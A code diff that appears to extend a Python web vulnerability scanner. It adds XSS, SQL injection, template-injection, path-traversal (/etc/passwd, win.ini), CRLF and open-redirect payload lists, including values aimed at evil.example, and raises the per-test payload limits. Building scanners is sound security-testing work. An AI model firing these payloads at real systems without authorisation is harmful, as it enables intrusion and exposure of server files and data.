@@ -124,10 +124,18 @@ XSS_PAYLOADS = [
     '<iframe src="javascript:alert(1)">',
 ]
 
+XSS_PAYLOADS += [
+    '"><svg/onload=alert(1)>',
+    "'><svg/onload=alert(1)>",
+    '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+    '<details open ontoggle=alert(1)>',
+    '<video><source onerror=alert(1)>',
+]
+
 def test_xss(url: str, session: requests.Session, params: List[Dict]):
     """Test for reflected XSS in all discovered parameters."""
     for param in params:
-        for payload in XSS_PAYLOADS[:8]:  # limit to first 8 for speed
+        for payload in XSS_PAYLOADS[:12]:  # limit to first 8 for speed
             try:
                 if param["type"] == "get":
                     test_url = _with_param(url, param["name"], payload)
@@ -253,6 +261,16 @@ def test_sqli_boolean(url: str, session: requests.Session, param: Dict):
             return True
     return False
 
+
+SQLI_PAYLOADS += [
+    ("' OR SLEEP(5)-- -", "mysql_sleep_dash"),
+    ("'; SELECT pg_sleep(5)--", "pg_sleep_dash"),
+    ("' AND 1=CONVERT(int,@@version)--", "mssql_convert"),
+    ("' UNION SELECT sqlite_version()--", "sqlite_version"),
+    ('" OR 1=1--', "double_or_true"),
+    ("') OR 1=1--", "paren_or_true"),
+    ("'||(SELECT 1)||'", "concat_probe"),
+]
 
 def test_sqli(url: str, session: requests.Session, params: List[Dict]):
     """Test for SQL injection via error detection, boolean and time-based."""
@@ -451,6 +469,21 @@ SSTI_RCE = {
     ],
 }
 
+SSTI_DETECTION += [
+    ("{{7331*3}}", "21993", "Jinja2/Twig"),
+    ("${7331*3}", "21993", "FreeMarker/JSP"),
+    ("<%= 7331*3 %>", "21993", "ERB/EJS"),
+    ("#{7331*3}", "21993", "Ruby"),
+    ("[[7331*3]]", "21993", "Generic"),
+    ("*{7331*3}", "21993", "Thymeleaf"),
+    ("{7331*3}", "21993", "Smarty"),
+    ("<%= 7*7 %>", "49", "ERB/EJS"),
+    ("#{7*7}", "49", "Ruby"),
+    ("[[7*7]]", "49", "Generic"),
+    ("{{7*'7'}}", "7777777", "Jinja2"),
+    ("${7*7}", "49", "JSP/EL"),
+]
+
 def test_ssti(url: str, session: requests.Session, params: List[Dict]):
     """Test for Server-Side Template Injection with a baseline guard."""
     for param in params:
@@ -543,13 +576,21 @@ LFI_INDICATORS = [
     "Windows IP Configuration",
 ]
 
+PATH_TRAVERSAL_PAYLOADS += [
+    "..%2f..%2f..%2fetc%2fpasswd",
+    "..%5c..%5c..%5cwindows%5cwin.ini",
+    "%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+    "....//....//....//etc/passwd",
+    "/%2e%2e/%2e%2e/etc/passwd",
+]
+
 def test_path_traversal(url: str, session: requests.Session, params: List[Dict]):
     """Test for path traversal and LFI."""
     # Combine discovered params + known file params
     all_params = list({p["name"] for p in params} | set(FILE_PARAMS))
 
     for param_name in all_params:
-        for payload in PATH_TRAVERSAL_PAYLOADS[:12]:
+        for payload in PATH_TRAVERSAL_PAYLOADS[:16]:
             try:
                 test_url = _with_param(url, param_name, payload)
                 r = session.get(test_url, verify=False, timeout=8)
@@ -581,11 +622,17 @@ CRLF_PAYLOADS = [
 CRLF_PARAMS = ["next", "url", "redirect", "redirect_uri", "return", "returnTo",
                "return_url", "returnURL", "goto", "continue", "dest", "destination"]
 
+CRLF_PAYLOADS += [
+    "%0d%0aLocation:%20https://evil.example/",
+    "%0d%0aX-XSS-Protection:0",
+    "%0d%0a%0d%0a<svg/onload=alert(1)>",
+]
+
 def test_crlf(url: str, session: requests.Session):
     """CRLF injection: fire only when an injected header appears in
     the attack response but not the control response."""
     for param in CRLF_PARAMS:
-        for payload in CRLF_PAYLOADS[:4]:
+        for payload in CRLF_PAYLOADS[:7]:
             try:
                 test_url = _with_param(url, param, payload)
                 r = session.get(test_url, verify=False, timeout=8, allow_redirects=False)
@@ -659,6 +706,14 @@ REDIRECT_PARAMS = ["next", "url", "redirect", "redirect_uri", "redirect_url",
                    "return", "returnTo", "goto", "continue", "dest", "destination",
                    "target", "redir", "ref", "referrer", "forward"]
 
+REDIRECT_PAYLOADS += [
+    "//evil.example",
+    "https://evil.example",
+    "/%09/evil.example",
+    "https:evil.example",
+    "\\evil.example",
+]
+
 def test_open_redirect(url: str, session: requests.Session, oob=None):
     """Test for open redirects in common redirect params."""
     if oob is not None:
@@ -678,7 +733,7 @@ def test_open_redirect(url: str, session: requests.Session, oob=None):
                 pass
         return
     for param in REDIRECT_PARAMS:
-        for payload in REDIRECT_PAYLOADS[:8]:
+        for payload in REDIRECT_PAYLOADS[:13]:
             try:
                 test_url = _with_param(url, param, payload)
                 r = session.get(test_url, verify=False, timeout=8, allow_redirects=False)
